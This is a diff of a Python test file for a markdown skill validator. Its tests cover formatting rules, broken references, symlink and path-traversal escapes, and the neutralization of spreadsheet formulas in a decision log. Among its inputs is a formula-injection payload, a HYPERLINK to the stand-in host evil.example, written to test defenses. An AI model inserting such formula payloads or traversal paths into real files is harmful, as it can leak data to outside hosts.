@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import concurrent.futures
 import shutil
 import sys
 import tempfile
@@ -12,7 +13,13 @@ REPO_ROOT = Path(__file__).resolve().parent.parent
 if str(REPO_ROOT) not in sys.path:
     sys.path.insert(0, str(REPO_ROOT))
 
-from tools.validate import EXPECTED_PRINCIPLES, check_markdown_hygiene, parse_frontmatter, validate_skill_dir
+from tools.validate import (
+    EXPECTED_PRINCIPLES,
+    analyze_fences,
+    check_markdown_hygiene,
+    parse_frontmatter,
+    validate_skill_dir,
+)
 
 SKILL_DIR = REPO_ROOT / "skills" / "pstack"
 
@@ -34,17 +41,21 @@ class ValidateSkillTests(unittest.TestCase):
         self.assertEqual(len(workflows), 8)
         self.assertEqual(len(EXPECTED_PRINCIPLES), 24)
 
-    def test_detects_em_dash_hr_unclosed_fence_and_bad_python(self) -> None:
+    def test_detects_em_dash_hr_unclosed_fence_bad_python_and_nul_byte(self) -> None:
         lines = [
             "# Heading",
             "",
-            "Paragraph with forbidden — dash.",
+            "Paragraph with forbidden \u2014 dash.",
             "- item without blank line before list",
             "",
             "- - -",
             "",
             "```python",
             "def broken(:",
+            "```",
+            "",
+            "```python",
+            "x = 1\x00",
             "```",
             "",
             "```sh",
@@ -54,54 +65,151 @@ class ValidateSkillTests(unittest.TestCase):
         self.assertTrue(any("em-dash" in e for e in errs), errs)
         self.assertTrue(any("missing blank line before list" in e for e in errs), errs)
         self.assertTrue(any("horizontal rule" in e for e in errs), errs)
-        self.assertTrue(any("invalid Python snippet" in e for e in errs), errs)
+        self.assertTrue(any("invalid Python snippet" in e and "broken" not in e for e in errs), errs)
+        self.assertTrue(any("null bytes" in e for e in errs), errs)
         self.assertTrue(any("unclosed fenced code block" in e for e in errs), errs)
 
-    def test_ignores_lists_and_hr_inside_code_fences(self) -> None:
+    def test_exempts_dashes_in_code_and_links_and_dedents_indented_python(self) -> None:
         lines = [
             "# Heading",
             "",
-            "```markdown",
-            "Paragraph inside fence",
-            "- list inside fence needs no blank line",
+            "Inline `a \u2014 b` and [link](https://example.com/a\u2014b) are allowed.",
+            "",
+            "- step",
+            "",
+            "  ```python",
+            "  def answer():",
+            "      return 42",
+            "  ```",
+            "",
+            "```text",
+            "a \u2014 b",
             "---",
             "```",
-            "",
-            "- valid list after fence with blank line",
         ]
-        self.assertEqual(check_markdown_hygiene("fenced.md", lines), [])
+        self.assertEqual(check_markdown_hygiene("exempt.md", lines), [])
 
-    def test_rejects_multiline_or_emdash_frontmatter(self) -> None:
-        raw = "---\nname: pstack\ndescription: |\n  bad — block\n---\n# pstack\n"
-        _, _, _, errs = parse_frontmatter(raw)
-        self.assertTrue(any("block scalar" in e for e in errs), errs)
+    def test_rejects_yaml_block_scalar_variants_and_emdash_frontmatter(self) -> None:
+        for scalar in ("|", "|+", ">+", "|2", "|+2", "| # comment"):
+            raw = f"---\nname: pstack\ndescription: {scalar}\n---\n# pstack\n"
+            _, _, _, errs = parse_frontmatter(raw)
+            self.assertTrue(any("block scalar" in e for e in errs), (scalar, errs))
+
+        raw_dash = "---\nname: pstack\ndescription: bad \u2014 dash\n---\n# pstack\n"
+        _, _, _, errs = parse_frontmatter(raw_dash)
         self.assertTrue(any("em-dash" in e for e in errs), errs)
 
-    def test_detects_broken_reference_orphan_and_symlink(self) -> None:
+    def test_detects_relative_escapes_trailing_dotdot_notice_cursor_and_symlink_dir(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
             copy_dir = Path(tmp) / "pstack"
             shutil.copytree(SKILL_DIR, copy_dir)
 
+            # 1. Disconnected orphan cycle + symlink file
             orphan_a = copy_dir / "references" / "workflows" / "orphan-a.md"
             orphan_b = copy_dir / "references" / "workflows" / "orphan-b.md"
             orphan_a.write_text("# Orphan A\n\nSee `references/workflows/orphan-b.md`.\n", encoding="utf-8")
             orphan_b.write_text("# Orphan B\n\nSee `references/workflows/orphan-a.md`.\n", encoding="utf-8")
-            link_path = copy_dir / "references" / "escape.md"
-            link_path.symlink_to(orphan_a)
+            (copy_dir / "references" / "escape.md").symlink_to(orphan_a)
 
+            # 2. NOTICE.md still catches ~/.cursor while allowing the verified /deslop URL
+            notice = copy_dir / "references" / "NOTICE.md"
+            notice.write_text(notice.read_text(encoding="utf-8") + "\n~/.cursor/plugins\n", encoding="utf-8")
+
+            # 3. SKILL.md broken refs: ./references, ../, trailing .., angle bracket escape, fence broken ref
             skill_md = copy_dir / "SKILL.md"
             skill_md.write_text(
                 skill_md.read_text(encoding="utf-8")
-                + "\nSee `references/workflows/missing.md`, `references/./principles.md`, and `references/playbooks/../workflows/architect.md`.\n",
+                + "\nSee `references/workflows/missing.md`, `./references/principles.md`, `../principles.md`, "
+                "`references/playbooks/..`, and `references/../../outside.md<x>`.\n"
+                "\n```text\nreferences/workflows/fenced-missing.md\n```\n",
                 encoding="utf-8",
             )
 
             errs = validate_skill_dir(copy_dir)
             self.assertTrue(any("missing.md" in e for e in errs), errs)
-            self.assertTrue(any("non-normalized" in e for e in errs), errs)
+            self.assertTrue(any("./references/principles.md" in e for e in errs), errs)
+            self.assertTrue(any("../principles.md" in e for e in errs), errs)
+            self.assertTrue(any("references/playbooks/.." in e for e in errs), errs)
+            self.assertTrue(any("outside.md" in e for e in errs), errs)
+            self.assertTrue(any("fenced-missing.md" in e for e in errs), errs)
+            self.assertTrue(any("~/.cursor" in e for e in errs), errs)
             self.assertTrue(any("orphan-a.md" in e for e in errs), errs)
             self.assertTrue(any("orphan-b.md" in e for e in errs), errs)
             self.assertTrue(any("symlinks are not allowed" in e for e in errs), errs)
+
+    def test_does_not_read_external_symlinked_principles_file(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            outside = Path(tmp) / "secret.md"
+            outside.write_text("### TOP-SECRET-MARKER\n", encoding="utf-8")
+            copy_dir = Path(tmp) / "pstack"
+            shutil.copytree(SKILL_DIR, copy_dir)
+            principles = copy_dir / "references" / "principles.md"
+            principles.unlink()
+            principles.symlink_to(outside)
+
+            errs = validate_skill_dir(copy_dir)
+            self.assertTrue(any("symlink" in e for e in errs), errs)
+            self.assertFalse(any("TOP-SECRET-MARKER" in e for e in errs), errs)
+
+    def test_detects_duplicate_principle_and_index_only_in_frontmatter(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            copy_dir = Path(tmp) / "pstack"
+            shutil.copytree(SKILL_DIR, copy_dir)
+
+            principles = copy_dir / "references" / "principles.md"
+            principles.write_text(
+                principles.read_text(encoding="utf-8") + "\n### Laziness Protocol\n\nDuplicate.\n",
+                encoding="utf-8",
+            )
+
+            skill_md = copy_dir / "SKILL.md"
+            skill_txt = skill_md.read_text(encoding="utf-8")
+            skill_txt = skill_txt.replace("`Laziness Protocol`", "Laziness Protocol", 1)
+            skill_txt = skill_txt.replace(
+                "description: ",
+                "description: See `Laziness Protocol` ",
+                1,
+            )
+            skill_md.write_text(skill_txt, encoding="utf-8")
+
+            errs = validate_skill_dir(copy_dir)
+            self.assertTrue(any("duplicate H3 headings" in e for e in errs), errs)
+            self.assertTrue(any("Principles Index missing backticked principle 'Laziness Protocol'" in e for e in errs), errs)
+
+    def test_show_me_your_work_log_decision_neutralizes_quoted_formula_and_locks_header(self) -> None:
+        smyw = (SKILL_DIR / "references" / "workflows" / "show-me-your-work.md").read_text(encoding="utf-8")
+        _, blocks, _ = analyze_fences(smyw.splitlines())
+        py_blocks = [lines for _, lang, lines in blocks if lang == "python"]
+        self.assertEqual(len(py_blocks), 1)
+
+        ns: dict[str, object] = {}
+        exec("\n".join(py_blocks[0]), ns)
+        log_decision = ns["log_decision"]
+
+        with tempfile.TemporaryDirectory() as tmp:
+            log_path = str(Path(tmp) / "decisions.tsv")
+
+            def worker(idx: int) -> None:
+                log_decision(
+                    log_path,
+                    "verify",
+                    f'"=HYPERLINK("http://evil.example/?i={idx}","open")"',
+                    "check formula neutralization",
+                    "test:1",
+                    "ok",
+                )
+
+            with concurrent.futures.ThreadPoolExecutor(max_workers=6) as pool:
+                list(pool.map(worker, range(6)))
+
+            rows = Path(log_path).read_text(encoding="utf-8").splitlines()
+            self.assertEqual(len(rows), 7)
+            self.assertEqual(rows[0], "ts\tphase\tdecision\twhy\tevidence\tresult")
+            self.assertEqual(sum(1 for r in rows if r.startswith("ts\tphase\t")), 1)
+            for row in rows[1:]:
+                cols = row.split("\t")
+                self.assertEqual(len(cols), 6)
+                self.assertTrue(cols[2].startswith("'"), cols[2])
 
 
 if __name__ == "__main__":
